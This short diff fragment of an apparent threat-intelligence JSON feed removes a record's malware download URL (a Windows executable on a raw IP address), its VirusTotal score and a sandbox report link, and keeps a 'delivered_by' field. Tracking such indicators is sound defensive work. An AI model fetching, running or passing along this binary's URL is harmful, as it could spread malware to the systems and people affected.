-      "url": "http://91.92.47.16/bins/win.exe",
-      "virustotal": "2/69",
-      "sandbox_report": "https://tria.ge/270101-akmncsy18p",
       "delivered_by": "NemesIIS"
     },
     {
